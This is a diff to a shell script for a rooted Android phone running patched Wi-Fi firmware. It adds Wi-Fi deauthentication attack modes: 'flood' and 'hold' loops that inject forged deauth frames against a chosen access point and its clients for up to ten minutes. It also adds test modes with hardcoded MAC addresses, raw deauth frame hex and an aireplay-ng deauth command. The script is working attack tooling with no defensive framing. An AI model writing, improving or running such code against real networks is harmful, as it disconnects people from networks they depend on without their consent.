@@ -18,12 +18,20 @@ fw_monitor() {
   /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
   sleep 6
 }
+SEQ=0
 deauth_send() {
   B=$(echo "$1" | tr -d ':')
   DA=$(echo "$2" | tr -d ':')
-  HX="c0000000${DA}${B}${B}00000700"
   i=0
-  while [ "$i" -lt "$3" ]; do $BIN inject "$HX" >/dev/null 2>&1; i=$((i+1)); sleep 0.1; done
+  while [ "$i" -lt "$3" ]; do
+    $BIN setch 11 >/dev/null 2>&1
+    SEQ=$(( (SEQ + 1) % 4096 ))
+    SL=$(printf "%02x" $(( (SEQ << 4) & 0xff )))
+    SH=$(printf "%02x" $(( (SEQ >> 4) & 0xff )))
+    HX="c0000000${DA}${B}${B}${SL}${SH}0700"
+    $BIN inject "$HX" >/dev/null 2>&1
+    i=$((i+1)); sleep 0.05
+  done
 }
 case "$1" in
   scan)
@@ -118,6 +126,33 @@ case "$1" in
     $BIN clients "$BSSID" "$CH" "$SECS" 2>&1
     /system/bin/cmd wifi set-wifi-enabled enabled >/dev/null 2>&1
     ;;
+  flood)
+    MODE="$2"; BSSID="$3"; LIST="$4"; DUR="${5:-600}"
+    APPD=/data/media/0/Android/data/org.roofvsfox.s10ctl/files
+    echo "flood mode=$MODE bssid=$BSSID dur=$DUR list=$LIST"
+    rm -f "$APPD/stop" 2>/dev/null
+    fw_nexmon
+    T0=$(date +%s)
+    CY=0
+    while :; do
+      NOW=$(date +%s)
+      if [ $((NOW - T0)) -ge "$DUR" ]; then echo "time is up"; break; fi
+      if [ -f "$APPD/stop" ]; then rm -f "$APPD/stop"; echo "stopped by app"; break; fi
+      deauth_send "$BSSID" ff:ff:ff:ff:ff:ff 2
+      if [ "$MODE" = "all" ]; then
+        OLDIFS=$IFS; IFS=','
+        for M in $LIST; do [ -n "$M" ] && deauth_send "$BSSID" "$M" 1; done
+        IFS=$OLDIFS
+      elif [ "$MODE" = "one" ]; then
+        deauth_send "$BSSID" "$LIST" 2
+      fi
+      CY=$((CY+1))
+      sleep 0.2
+    done
+    echo "cycles=$CY"
+    fw_monitor
+    echo "done"
+    ;;
   kickall)
     BSSID="$2"; LIST="$3"; N="${4:-10}"
     echo "kickall bssid=$BSSID n=$N list=$LIST"
@@ -150,6 +185,76 @@ case "$1" in
     sleep 8
     echo "path=$(cat /sys/module/dhd/parameters/firmware_path)"
     cat /sys/module/dhd/parameters/info_string 2>/dev/null | tail -2
+    ;;
+  injloop)
+    i=0; ok=0
+    while [ "$i" -lt 10 ]; do
+      OUT=$($BIN inject c00000000025d3d01165889e968ac70e889e968ac70e00000700 2>&1)
+      echo "i=$i $OUT"
+      i=$((i+1))
+    done
+    ;;
+  hold)
+    MODE="$2"; BSSID="$3"; LIST="$4"; DUR="${5:-60}"
+    APPD=/data/media/0/Android/data/org.roofvsfox.s10ctl/files
+    echo "hold mode=$MODE bssid=$BSSID dur=$DUR"
+    rm -f "$APPD/stop" 2>/dev/null
+    fw_nexmon
+    $BIN mononly 0x100B
+    T0=$(date +%s); CY=0
+    while :; do
+      NOW=$(date +%s); [ $((NOW-T0)) -ge "$DUR" ] && break
+      [ -f "$APPD/stop" ] && { rm -f "$APPD/stop"; echo stopped; break; }
+      deauth_send "$BSSID" ff:ff:ff:ff:ff:ff 1
+      if [ "$MODE" = "all" ]; then
+        OLDIFS=$IFS; IFS=','
+        for M in $LIST; do [ -n "$M" ] && deauth_send "$BSSID" "$M" 2; done
+        IFS=$OLDIFS
+      elif [ "$MODE" = "one" ]; then
+        deauth_send "$BSSID" "$LIST" 2
+      fi
+      CY=$((CY+1)); sleep 1.0
+    done
+    echo "cycles=$CY"
+    fw_monitor
+    echo done
+    ;;
+  inj3)
+    $BIN mononly 0x100B
+    i=0
+    while [ "$i" -lt 3 ]; do
+      deauth_send 88:9E:96:8A:C7:0E 00:25:D3:D0:11:65 1
+      echo "shot $i"
+      sleep 3
+      i=$((i+1))
+    done
+    ;;
+  injmon)
+    $BIN mononly 0x100B
+    R=0
+    while [ "$R" -lt 4 ]; do
+      deauth_send 88:9E:96:8A:C7:0E 00:25:D3:D0:11:65 5
+      echo "round $R"
+      sleep 3
+      R=$((R+1))
+    done
+    ;;
+  airdeauth)
+    $BIN monup 0x100B
+    LD_PRELOAD=/system/lib64/libnexmon.so /system/bin/aireplay-ng --ignore-negative-one --deauth 3 -a 88:9E:96:8A:C7:0E wlan0 2>&1 | tr '\r' '\n' | tail -5
+    ;;
+  injrounds)
+    R=0
+    while [ "$R" -lt 5 ]; do
+      deauth_send 88:9E:96:8A:C7:0E 00:25:D3:D0:11:65 5
+      echo "round $R done"
+      sleep 3
+      R=$((R+1))
+    done
+    ;;
+  injtest)
+    $BIN inject c00000000025d3d01165889e968ac70e889e968ac70e00000000
+    /system/bin/ip link set wlan0 up 2>&1 | head -2
     ;;
   fw)
     cat /sys/module/dhd/parameters/firmware_path 2>&1; echo; cat /sys/module/dhd/parameters/info_string 2>&1 | tail -2
